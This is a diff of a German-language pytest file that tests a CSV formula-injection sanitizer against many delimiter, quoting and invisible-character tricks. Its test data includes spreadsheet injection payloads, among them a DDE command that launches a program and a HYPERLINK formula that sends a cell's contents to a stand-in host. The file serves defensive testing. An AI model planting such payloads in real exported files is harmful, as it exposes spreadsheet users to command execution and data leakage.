@@ -354,7 +354,9 @@ def test_csv_zellen_mit_formelanfang_werden_entschaerft(tmp_path, zelle):
     erg = a.schreibe("Liste", "csv", f"name,wert\nx,{zelle}\n", "modell")
     zeilen = erg.pfad.read_text(encoding="utf-8").splitlines()
     zelle_aus = zeilen[1].split(",", 1)[1]
-    assert zelle_aus[0] == "'" and zelle_aus[1:] == zelle
+    # TASK-148 (SEC-F-31): ein Tabulator ist Zellgrenze, das ``'`` steht daher hinter ihm, nie vor ihm
+    vorn = zelle[: len(zelle) - len(zelle.lstrip("\t"))]
+    assert zelle_aus == vorn + "'" + zelle[len(vorn):]
 
 
 def test_csv_harmlose_zellen_bleiben_unveraendert(tmp_path):
@@ -413,10 +415,156 @@ def test_csv_zelle_mit_doppelten_anfuehrungszeichen_wird_vor_der_pruefung_entquo
         zeile = a.schreibe("Liste", "csv", text, "modell").pfad.read_text(encoding="utf-8").splitlines()[1]
         if zelle == '" ""=1"""':  # beginnt mit Leerzeichen und Anführungszeichen, kein Formelzeichen
             continue
-        assert "\"'" in zeile or ",'" in zeile or zeile.startswith(("'", "\"'")), zeile
+        # TASK-148 (SEC-F-31): nach einem Tabulator steht das ``'`` hinter ihm (Tabulator = Zellgrenze)
+        assert "\"'" in zeile or ",'" in zeile or zeile.startswith(("'", "\"'")) or "\t'" in zeile, zeile
 
 
 def test_csv_zelle_mit_escape_ohne_formel_bleibt_unveraendert(tmp_path):
     a, _ = _aus(tmp_path, formate=("md", "csv"))
     text = 'kopf,wert\nx,"sagt ""hallo"" laut"\ny,"=-ok"\n'.replace('"=-ok"', '"5 ""=""x"')
     assert a.schreibe("Liste", "csv", text, "modell").pfad.read_text(encoding="utf-8") == text
+
+
+# --- TASK-148: CSV-Formelschutz lesart-unabhängig (F-19, F-20, SEC-F-30..32) ---------------------------------------
+
+_TRENNER = (",", ";", "\t", "|")
+_LEERRAUM = (" \t\ufeff\u00a0\u200b\u200c\u200d\u2060\u3000\x0b\x0c\u00ad\u2000\u2001\u2002\u2003\u2004\u2005"
+              "\u2006\u2007\u2008\u2009\u200a\u202f\u205f\u1680\u180e")
+
+
+def _ungeschuetzte_zellen(text: str) -> list[str]:
+    """Liest ``text`` mit jedem Trennzeichen, mit und ohne ``skipinitialspace``; liefert Zellen mit Formelanfang."""
+    import csv
+    import io
+    import re
+
+    zahl = re.compile(r"[-+]?\d+(?:[.,]\d+)?")
+    text = text.removeprefix("\ufeff")  # Tabellenprogramme lesen ein BOM am Dateianfang als Kodierungsmarke
+    treffer: list[str] = []
+    for trenner in _TRENNER:
+        for skip in (False, True):
+            for zeile in csv.reader(io.StringIO(text, newline=""), delimiter=trenner, skipinitialspace=skip):
+                for zelle in zeile:
+                    roh = zelle.lstrip(_LEERRAUM)
+                    if len(roh) > 1 and roh[0] in "=+-@" and not zahl.fullmatch(roh):
+                        treffer.append(f"{trenner!r}/{skip}: {zelle!r}")
+    return treffer
+
+
+_BELEGE = [
+    "a, \"\n=cmd|' /C calc'!A0\n\",b",  # F-19
+    'a,\ufeff"\n=1+1\n"',
+    'a,\u00a0"\n=1+1\n"',
+    'a;\t"\n-1+A1\n"',
+    ' "x\n@SUM(A1)\n"',
+    "a\t\t=1+1",  # F-20
+    "a\t \t=1+1",
+    "a\t\t@SUM(A1)",
+    "a\t\t-2+3",
+    'a,"x;=1+1"',  # SEC-F-30
+    'a,"x\n=1+1&"a"""',
+    'a;"x,=1+1"',
+    'a;"x\n=1+1"',
+    'a|"x\n@SUM(A1)"',
+    "a,\t=1+1",  # SEC-F-31
+    "\t=1+1",
+    "a;\t@SUM(A1)",
+    " \t\ufeff\u00a0=1+1",
+    '""=1+1',  # SEC-F-32
+    'a,""@SUM(A1)',
+    'a;""=""x""&A1',
+    '"=\n1+1"',  # SEC-F-77: zitierte Zelle, Formelzeichen vor Zeilenumbruch/Tab
+    '"=\r\n1+1"',
+    '"@\nSUM(A1)"',
+    '"-\n2+3"',
+    'a,"=\tHYPERLINK(""http://x"")"',
+    '"-5\n+2+3"',
+    "\"+1\n+cmd|' /C calc'!A0\"",
+    '"=,1"',
+    '"=|cmd"',
+    "\u200b=1+1",  # SEC-F-79: unsichtbare Zeichen zählen als Leerraum
+    "\u3000=1+1",
+    "\u2007=1+1",
+    "\x0b=1+1",
+    "\x0c=1+1",
+    "a,\u200b=1+1",
+    "\u2060@SUM(A1)",
+    "a;\u200d\u200c-2+3",
+]
+
+
+@pytest.mark.parametrize("text", _BELEGE)
+def test_csv_belege_f19_f20_sec_f30_bis_32_sind_in_jeder_lesart_geschuetzt(text):
+    from jarvis.core.ausgabe import entschaerfe_csv
+
+    assert _ungeschuetzte_zellen(text) != [], "Beleg ist keine Lücke der Ausgangslage"
+    assert _ungeschuetzte_zellen(entschaerfe_csv(text)) == []
+
+
+def test_csv_fuzzkorpus_ist_in_jeder_lesart_geschuetzt():
+    import itertools
+
+    from jarvis.core.ausgabe import entschaerfe_csv
+
+    vorlaeufe = ("", " ", "\t", "\ufeff", "\u00a0", " \t\ufeff\u00a0")
+    nutzlasten = ("=1+1", '=""x""&A1', "@SUM(A1)", "-2+3", "+cmd|' /C calc'!A0", '""=1', "=1\n=2")
+    # SEC-F-77: zitierte Zellen mit eingebetteten Zeilenumbrüchen/Tabs; SEC-F-79: unsichtbare Zeichen
+    zitiert = ('"=\n1+1"', '"=\r\n1+1"', '"-5\n+2+3"', '"=\tHYPERLINK(""x"")"', '"@\nSUM(A1)"', '"-\n2+3"',
+               '"+1\n+cmd|\' /C calc\'!A0"', '"=,1"', '"=|1"', '"=\t1"')
+    for pre, vor, nutz in itertools.product(("", "a,", "a;", "a\t", "a|", "a\n"), vorlaeufe, zitiert):
+        for unsichtbar in ("", "\u200b", "\u3000", "\x0b", "\x0c", "\u2060\u200d"):
+            text = f"{pre}{unsichtbar}{vor}{nutz}"
+            assert _ungeschuetzte_zellen(entschaerfe_csv(text)) == [], repr(text)
+            text = f'{pre}"{vor}{unsichtbar}{nutz[1:]}'
+            assert _ungeschuetzte_zellen(entschaerfe_csv(text)) == [], repr(text)
+    praefixe = ("", "a,", "a;", "a\t", "a|", "a\n", 'a,"x\n', 'a;"x', 'a|"x;', '"x"', 'a,"', 'a,""')
+    anzahl = 0
+    for pre, vor, quote, nutz, suffix in itertools.product(praefixe, vorlaeufe, ("", '"', '""'), nutzlasten,
+                                                           ("", '"', "\n", ",b")):
+        text = f"{pre}{vor}{quote}{nutz}{suffix}"
+        anzahl += 1
+        assert _ungeschuetzte_zellen(entschaerfe_csv(text)) == [], repr(text)
+    assert anzahl > 3000
+
+
+@pytest.mark.parametrize("text", [
+    'x,"x ""=a"""\n', 'a,"""a"""\n', 'a,"""-a"""\n', 'a,""""""\n', "a,\"\"\n", "-5,+3,-1.5\n", 'a,"+3,5"\n',
+    '"-"\n', 'a,"-"\n', '"+3,5"\n', '"Zeile\n-5"\n',
+    "-,=,+,@\n", "email@x.de,a-b\n", 'a,"Zitat: ""=nicht vorn"""\n', 'k,"Zeile\nzwei"\n', "a\t-5\t-\n",
+    'a, "x ""=a"""\n', "Anna,12\nBen,-\n",
+])
+def test_csv_normale_zellen_bleiben_byte_gleich(text):
+    from jarvis.core.ausgabe import entschaerfe_csv
+
+    assert entschaerfe_csv(text) == text
+
+
+def test_csv_zitierte_zelle_zahl_trenner_formel_ist_in_jeder_lesart_geschuetzt():
+    """F-01 (Kritiker): Die Zahlenausnahme gilt nur für den ganzen Zellinhalt, nicht für das Stück bis zum Trenner."""
+    import itertools
+
+    from jarvis.core.ausgabe import entschaerfe_csv
+
+    praefixe = ("", "a,", "a,b\n", "x;", "a|")
+    zahlen = ("-1", "+1", "-0,5", "+12.5")
+    trenner = (",", ";", "\t", "|", "\n", "\r\n")
+    nutzlasten = ("+cmd|' /C calc'!A0", '+HYPERLINK(""http://x/?""&A1)', "=1+1")
+    anzahl = 0
+    for pre, zahl, tr, nutz in itertools.product(praefixe, zahlen, trenner, nutzlasten):
+        text = f'{pre}"{zahl}{tr}{nutz}"'
+        anzahl += 1
+        assert _ungeschuetzte_zellen(entschaerfe_csv(text)) == [], repr(text)
+    assert anzahl == 360
+
+
+@pytest.mark.parametrize("text", ['\ufeff"=1+2",x\n', '\ufeff"@SUM(1)"\n', '\ufeff=1+2,x\n', '\ufeff"-cmd|x",y\n'])
+def test_csv_bom_am_dateianfang_vor_zitierter_formel(text):
+    """SEC-F-84: ein BOM vor einer zitierten Formelzelle darf den Schutz nicht aushebeln."""
+    from jarvis.core.ausgabe import entschaerfe_csv
+
+    assert _ungeschuetzte_zellen(text) != [], "Beleg ist keine Lücke der Ausgangslage"
+    ergebnis = entschaerfe_csv(text)
+    assert ergebnis != text
+    assert _ungeschuetzte_zellen(ergebnis) == []
+    assert ergebnis.startswith("\ufeff")
+
